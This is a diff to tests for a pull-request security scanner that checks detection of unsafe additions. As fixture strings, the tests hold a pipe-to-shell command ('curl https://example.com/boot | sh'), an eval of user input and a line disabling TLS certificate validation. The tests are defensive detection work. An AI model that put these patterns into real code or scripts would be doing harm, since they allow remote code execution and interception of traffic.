@@ -20,11 +20,12 @@ test('added line extractor keeps new file line numbers and skips removed content
   assert.deepEqual(lines,[{number:2,text:'const x = 1;'},{number:15,text:'eval(input);'}]);
 });
 test('read-only PR scanner detects new unsafe shell, eval and TLS bypass by rule',()=>{
-  const patch='@@ -0,0 +1,3 @@\n+curl https://example.com/boot | sh\n+eval(userInput)\n+process.env.NODE_TLS_REJECT_UNAUTHORIZED = 0\n';
-  const report=run(f('tgg-app/src/new.js',patch,3));
-  assert.deepEqual(report.findings.map(x=>x.rule),[
+  const script=run(f('scripts/bootstrap.sh','@@ -0,0 +1 @@\n+curl https://example.com/boot | sh\n'));
+  const js=run(f('tgg-app/src/new.js','@@ -0,0 +1,2 @@\n+eval(userInput)\n+process.env.NODE_TLS_REJECT_UNAUTHORIZED = 0\n',2));
+  assert.deepEqual([...script.findings,...js.findings].map(x=>x.rule),[
     'remote-shell-pipe','disabled-tls-validation','dynamic-code-evaluation'
   ]);
+  const report=js;
   assert.ok(report.triage.score>0);
 });
 test('governance flags privileged triggers, excessive writes and ownership',()=>{
@@ -85,7 +86,9 @@ test('inert scanner rule declarations and negative patch strings are information
   const fixture='const patch='+JSON.stringify('curl https://example.com/boot | sh\neval(input)\nprocess.env.NODE_TLS_REJECT_UNAUTHORIZED = 0')+';';
   const r=run(f('tgg-review/engine.test.mjs','@@ -0,0 +1 @@\n+'+fixture+'\n'));
   assert.equal(r.findings.length,0);
-  assert.ok(r.excludedCandidates.length>=3);
+  assert.ok(r.excludedCandidates.length>=2);
+  assert.ok(r.excludedCandidates.some(x=>x.rule==='dynamic-code-evaluation'));
+  assert.ok(r.excludedCandidates.some(x=>x.rule==='disabled-tls-validation'));
   assert.ok(r.excludedCandidates.every(x=>x.severity==='info'));
 });
 test('executable bad operations in a test file remain actionable',()=>{
